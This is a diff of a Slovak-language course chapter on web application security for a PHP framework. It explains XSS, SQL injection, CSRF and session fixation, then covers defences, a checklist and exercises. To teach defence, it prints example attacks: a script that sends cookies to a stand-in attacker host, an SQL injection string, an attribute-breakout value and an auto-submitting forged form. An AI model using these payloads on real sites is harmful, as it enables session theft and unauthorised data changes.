@@ -3,13 +3,43 @@
 Webová aplikácia je dostupná komukoľvek, preto musí počítať s tým, že niektorí používatelia budú posielať úmyselne upravené žiadosti. Framework niektoré
 útoky sťažuje, ale za bezpečnosť aplikácie je zodpovedný vývojár. V tejto kapitole sú zhrnuté najdôležitejšie zásady.
 
+Možno si hovoríte, že semestrálnu prácu nikto napádať nebude. Bezpečnosť však nie je doplnok, ktorý sa pridá na konci, ale spôsob, akým sa píše
+každý riadok kódu. Väčšina zraniteľností nevzniká zložitými trikmi, ale obyčajnou nepozornosťou: zabudnutým ošetrením výpisu, SQL dopytom
+poskladaným z reťazcov alebo chýbajúcou kontrolou vlastníka záznamu. Práve tieto chyby sa každoročne objavujú v rebríčku
+[OWASP Top 10](https://owasp.org/www-project-top-ten/) najčastejších rizík webových aplikácií. A návyky, ktoré si osvojíte teraz, si
+prenesiete do praxe.
+
+V tejto kapitole sa dozviete:
+
+- ako fungujú najčastejšie útoky na webové aplikácie (XSS, SQL injection, CSRF, _mass assignment_, _session fixation_) a ako sa im brániť,
+- čo pre bezpečnosť robí framework Vaííčko a čo musíte zabezpečiť sami,
+- ako skontrolovať aplikáciu pred jej odovzdaním (kontrolný zoznam na konci kapitoly).
+
 > __Základné pravidlo:__ Všetko, čo prichádza od používateľa (GET a POST parametre, cookies, nahrané súbory, HTTP hlavičky), môže obsahovať čokoľvek.
 > Nikdy tomu slepo neverte.
+
+Prakticky všetky útoky v tejto kapitole majú spoločnú príčinu: __dáta od používateľa sa dostanú do kontextu, kde sa interpretujú ako kód__ –
+do HTML stránky (XSS), do SQL príkazu (SQL injection) alebo do súboru, ktorý server spustí (nahrávanie súborov). Obrana je preto vždy podobná:
+dáta pred vložením do iného kontextu správne ošetriť, alebo ich odovzdať oddelene od kódu.
 
 ## XSS (Cross-Site Scripting)
 
 Ak aplikácia vypíše text od používateľa do HTML stránky bez úpravy, útočník môže do stránky vložiť vlastný JavaScript, ktorý sa spustí v prehliadači
 iných používateľov (napr. príspevok s textom `<script>...</script>`).
+
+Ako by taký útok vyzeral? Útočník pridá do diskusie príspevok s textom:
+
+```html
+Pekný článok!<script>new Image().src = 'https://utocnik.example/?c=' + document.cookie;</script>
+```
+
+Ak pohľad vypíše text príspevku bez úpravy (`<?= $post->getText() ?>`), prehliadač každého návštevníka diskusie skript spustí, akoby bol
+súčasťou aplikácie. Skript môže odoslať útočníkovi cookies (vrátane identifikátora session, s ktorým sa útočník prihlási ako obeť), meniť obsah
+stránky, alebo v mene prihláseného používateľa odosielať žiadosti. Rozlišujú sa dva hlavné typy XSS:
+
+- __Uložené (_stored_) XSS__ – škodlivý kód sa uloží do databázy (príspevok, komentár, meno v profile) a spustí sa každému, kto si stránku zobrazí.
+- __Odrazené (_reflected_) XSS__ – škodlivý kód je súčasťou URL adresy (napr. `?search=<script>...`) a aplikácia ho „odrazí“ späť do stránky,
+  napr. vo vete _„Výsledky pre: ...“_. Útočník musí obeť nalákať na kliknutie na pripravený odkaz.
 
 __Ochrana:__ Každý text, ktorý pochádza od používateľa (aj ten, ktorý je uložený v databáze), vypisujte v pohľade cez funkciu `e()`. Funkcia je
 dostupná v celej aplikácii a nahradí znaky so špeciálnym významom v HTML (`<`, `>`, `&`, `"`, `'`) ich HTML entitami, takže sa zobrazia ako text
@@ -19,6 +49,14 @@ a prehliadač ich nevykoná. Hodnotu `null` vypíše ako prázdny reťazec:
 <p><?= e($post->getText()) ?></p>
 <input type="text" name="title" value="<?= e($title) ?>">
 ```
+
+Funkcia `e()` je skratkou pre PHP funkciu `htmlspecialchars()` s bezpečnými nastaveniami (ošetrenie jednoduchých aj dvojitých úvodzoviek,
+kódovanie UTF-8). Text útočníka z predchádzajúceho príkladu sa po ošetrení dostane do HTML ako `&lt;script&gt;...`, takže ho prehliadač
+zobrazí ako obyčajný text a nespustí. Ošetrenie úvodzoviek je dôležité najmä pri výpise do hodnôt atribútov – bez neho by hodnota
+`" onfocus="alert(1)` „vyskočila“ z atribútu `value` a pridala do značky vlastný atribút s JavaScriptom.
+
+> __Zásada:__ Ošetruje sa pri __výpise__, nie pri ukladaní. Do databázy ukladajte text presne tak, ako ho používateľ zadal, a funkciu `e()`
+> použite v pohľade. Ten istý text totiž môžete neskôr potrebovať v inom kontexte (JSON, e-mail, export do CSV), kde by HTML entity prekážali.
 
 Funkcia `e()` nestačí v týchto situáciách:
 
@@ -114,6 +152,22 @@ $posts = Post::getAll("`text` LIKE '%" . $request->value('search') . "%'");
 $posts = Post::getAll('`text` LIKE ?', ['%' . $request->value('search') . '%']);
 ```
 
+Prečo je prvý zápis nebezpečný? Predstavte si, že používateľ do vyhľadávania zadá text `' OR '1'='1`. Spojením reťazcov vznikne podmienka:
+
+```sql
+`text` LIKE '%' OR '1'='1%'
+```
+
+Apostrof v zadanom texte ukončil reťazec a zvyšok sa stal súčasťou SQL príkazu. Podmienka je teraz pravdivá pre každý riadok. Pri vyhľadávaní to
+„len“ zobrazí všetky záznamy, no rovnakým spôsobom sa dá v prihlasovacom formulári obísť kontrola hesla, alebo pomocou `UNION SELECT` čítať
+dáta z iných tabuliek (napr. hashe hesiel z tabuľky `users`).
+
+Pri parametrizovanom dopyte (_prepared statement_) sa SQL príkaz s otáznikmi a hodnoty odovzdávajú __oddelene__. Hodnoty sa do príkazu
+dostanú vždy len ako dáta, nikdy ako jeho súčasť – buď ich databáza doplní až po analýze príkazu, alebo ich (ako vo Vaííčku, kde má PDO zapnuté
+emulované prepared statements) knižnica PDO pred odoslaním správne ošetrí. Apostrof v hodnote je preto len obyčajný znak, ktorý sa
+hľadá v texte. Vy sa o žiadne ošetrovanie starať nemusíte – stačí hodnoty nevkladať do SQL príkazu ručne. Framework Vaííčko parametre podporuje vo všetkých metódach modelu, ktoré prijímajú podmienku (`getAll()`, `getCount()`,
+`getAllRelated()`) aj v metóde `executeRawSQL()`.
+
 __Ochrana:__ Hodnoty od používateľa posielajte vždy ako parametre (znak `?` v podmienke). Pozor na parameter `orderBy` metódy `getAll()`, ten sa do SQL
 príkazu vkladá priamo. Ak má používateľ možnosť zvoliť zoradenie, povoľte len hodnoty zo zoznamu:
 
@@ -129,7 +183,10 @@ $posts = Post::getAll(orderBy: $orderBy);
 * Nepoužívajte funkcie `md5()` ani `sha1()`, na hashovanie hesiel nie sú vhodné.
 * Pri neúspešnom prihlásení neprezrádzajte, či bol zlý login alebo heslo.
 
-Príklad je v článku [Autentifikácia](25-Autentifikácia).
+Hash je jednosmerný – z uloženého hashu sa pôvodné heslo nedá vypočítať. Funkcia `password_hash()` navyše ku každému heslu pridá náhodnú soľ
+a používa zámerne pomalý algoritmus, takže ani pri úniku databázy útočník nemôže rýchlo vyskúšať milióny hesiel. Funkcie `md5()` a `sha1()`
+sú naopak navrhnuté tak, aby boli čo najrýchlejšie, a pre bežné heslá existujú hotové tabuľky ich hashov. Princíp je podrobnejšie vysvetlený
+a príklad je v článku [Autentifikácia](25-Autentifikácia).
 
 ## Autorizácia a identifikátory v URL adrese
 
@@ -154,8 +211,40 @@ Akcie, ktoré menia dáta (uloženie, zmazanie a pod.), vykonávajte len metódo
 (metóda _GET_) môže otvoriť aj iná stránka, napr. pomocou obrázka `<img src="http://localhost/?c=post&a=delete&id=5">`.
 
 Iná stránka však môže prehliadač prinútiť odoslať aj formulár metódou _POST_. Prehliadač k žiadosti pripojí cookie so _session_ a aplikácia ju vykoná
-v mene prihláseného používateľa. Tento útok sa nazýva __CSRF__ (_Cross-Site Request Forgery_). Framework proti nemu ochranu neobsahuje. Ak ju chcete
-doplniť, každý formulár musí obsahovať náhodný token uložený v _session_, ktorý iná stránka nepozná. Jednoduchá pomocná trieda
+v mene prihláseného používateľa. Tento útok sa nazýva __CSRF__ (_Cross-Site Request Forgery_).
+
+Priebeh útoku si predstavte takto: používateľ je prihlásený vo vašej aplikácii a v inej záložke otvorí stránku útočníka. Tá obsahuje skrytý
+formulár, ktorý JavaScript ihneď odošle na vašu aplikáciu:
+
+```html
+<form id="f" method="post" action="http://localhost/?c=post&a=delete">
+    <input type="hidden" name="id" value="5">
+</form>
+<script>document.getElementById('f').submit();</script>
+```
+
+```mermaid
+sequenceDiagram
+    participant P as Prehliadač obete
+    participant U as Stránka útočníka
+    participant S as Vaša aplikácia
+    participant DB as Databáza
+    P->>S: prihlásenie, prehliadač dostane cookie PHPSESSID
+    P->>U: obeť otvorí stránku útočníka
+    U-->>P: HTML so skrytým formulárom
+    P->>S: POST ?c=post&a=delete, id=5 (+ cookie PHPSESSID)
+    S->>DB: session patrí prihlásenému používateľovi – DELETE príspevku 5
+    S-->>P: odpoveď (útočník ju ani nepotrebuje vidieť)
+```
+
+Aplikácia nemá ako rozoznať, že žiadosť neodoslal používateľ vedome – prišla z jeho prehliadača aj s jeho cookie. Kontrola metódy _POST_ ani
+autorizácia tu nepomôžu, pretože žiadosť je z pohľadu servera úplne legitímna.
+
+> __Poznámka:__ Moderné prehliadače k žiadostiam, ktoré iná stránka odošle metódou _POST_, často nepripoja cookies bez atribútu `SameSite`
+> (správajú sa, akoby mali hodnotu `Lax`). To útok sťažuje, ale nespoliehajte sa na to – správanie sa líši medzi prehliadačmi a ich verziami. Framework proti nemu ochranu neobsahuje. Ak ju chcete
+doplniť, každý formulár musí obsahovať náhodný token uložený v _session_, ktorý iná stránka nepozná. Útočník síce dokáže prinútiť prehliadač
+odoslať formulár, ale nedokáže si prečítať obsah vašej stránky (zabraňuje tomu pravidlo _Same-Origin Policy_ v prehliadači), a teda ani
+token, ktorý je v nej. Žiadosť bez správneho tokenu aplikácia odmietne. Jednoduchá pomocná trieda
 `App/Helpers/Csrf.php`:
 
 ```php
@@ -200,7 +289,10 @@ if (!$request->isPost() || !Csrf::isValid($request->post('csrf'))) {
 ## Session
 
 Po prihlásení je vhodné zmeniť identifikátor _session_, aby útočník nemohol použiť identifikátor, ktorý získal ešte pred prihlásením (útok _session
-fixation_). Framework to automaticky nerobí, môžete to však doplniť do vlastného autentifikátora:
+fixation_). Útok funguje tak, že útočník najskôr sám navštívi aplikáciu a získa platný identifikátor session. Ten potom podstrčí obeti (napr.
+cez zraniteľnosť na inej subdoméne alebo na zdieľanom počítači). Keď sa obeť prihlási, prihlásenie sa zapíše do session s identifikátorom, ktorý
+útočník pozná – a útočník je zrazu prihlásený ako obeť. Ak sa pri prihlásení vygeneruje nový identifikátor, starý stratí platnosť a útok zlyhá.
+Framework to automaticky nerobí, môžete to však doplniť do vlastného autentifikátora:
 
 ```php
     public function login(string $username, string $password): bool
@@ -241,3 +333,36 @@ public const SHOW_SQL_QUERY = false;
 - [ ] Akcie meniace dáta sú dostupné len metódou _POST_.
 - [ ] Nahrané súbory majú overený typ a náhodný názov.
 - [ ] `SHOW_EXCEPTION_DETAILS` a `SHOW_SQL_QUERY` sú vypnuté.
+
+## Čo robí framework a čo vy
+
+| Oblasť | Čo zabezpečí Vaííčko | Čo musíte urobiť vy |
+|---|---|---|
+| XSS | Poskytuje funkciu `e()`, voliteľne posiela hlavičku CSP. | Ošetriť každý výpis v pohľadoch, nepoužívať `innerHTML` s dátami od používateľa. |
+| SQL injection | Metódy modelu podporujú parametre `?`. | Hodnoty posielať ako parametre, `orderBy` brať len zo zoznamu povolených hodnôt. |
+| Heslá | Vzorový autentifikátor overuje heslo cez `password_verify()`. | Pri registrácii ukladať len `password_hash()`. |
+| Autorizácia | Volá `authorize()` pred každou akciou. | Implementovať `authorize()` v každom kontroléri vrátane kontroly vlastníka. |
+| Mass assignment | `setFromRequest()` vyžaduje zoznam povolených atribútov. | Do `$fillable` nezaradiť citlivé atribúty. |
+| CSRF | Nič. | Kontrolovať metódu _POST_, prípadne doplniť CSRF token. |
+| Session fixation | Nič. | Prípadne doplniť `session_regenerate_id(true)` po prihlásení. |
+| Chybové hlásenia | Detaily sa dajú vypnúť v konfigurácii. | Pred odovzdaním vypnúť `SHOW_EXCEPTION_DETAILS` a `SHOW_SQL_QUERY`. |
+
+## Zhrnutie
+
+- Všetky vstupy od používateľa považujte za potenciálne škodlivé, aj keď prechádzajú cez váš vlastný formulár.
+- Väčšina útokov vzniká, keď sa dáta dostanú do kontextu, kde sa vykonajú ako kód. Obranou je ošetrenie pri výpise (`e()`) a oddelenie dát od
+  kódu (parametre v SQL dopytoch).
+- O prístupe k akciám a záznamom rozhoduje vždy server, nie skryté tlačidlá v pohľade.
+- Akcie meniace dáta prijímajte len metódou _POST_ a zvážte ochranu CSRF tokenom.
+- Pred odovzdaním prejdite kontrolný zoznam a vypnite zobrazovanie detailov chýb.
+
+## Otázky a úlohy na precvičenie
+
+1. Vo vzorovej aplikácii dočasne vypíšte text príspevku bez funkcie `e()` a uložte príspevok s textom `<b>tučné</b><script>alert('XSS')</script>`.
+   Čo sa stane? Potom výpis opravte a porovnajte zdrojový kód stránky (Ctrl+U) pred a po oprave.
+2. Vysvetlite, prečo zadanie textu `' OR '1'='1` do vyhľadávania zmení výsledok dopytu poskladaného z reťazcov, ale nezmení výsledok
+   parametrizovaného dopytu.
+3. Zapnite CSP v režime „len hlásenie“, prejdite všetky stránky svojej aplikácie a opravte všetky hlásenia v konzole. Potom pravidlá vynúťte.
+4. Doplňte do svojej aplikácie triedu `Csrf` a použite ju vo všetkých formulároch, ktoré menia dáta. Overte, že formulár s chýbajúcim alebo
+   zmeneným tokenom (upravte ho vo vývojárskych nástrojoch) skončí chybou 403.
+5. Prejdite kontrolný zoznam na svojej semestrálnej práci a pri každej položke si poznačte, kde v kóde je splnená.
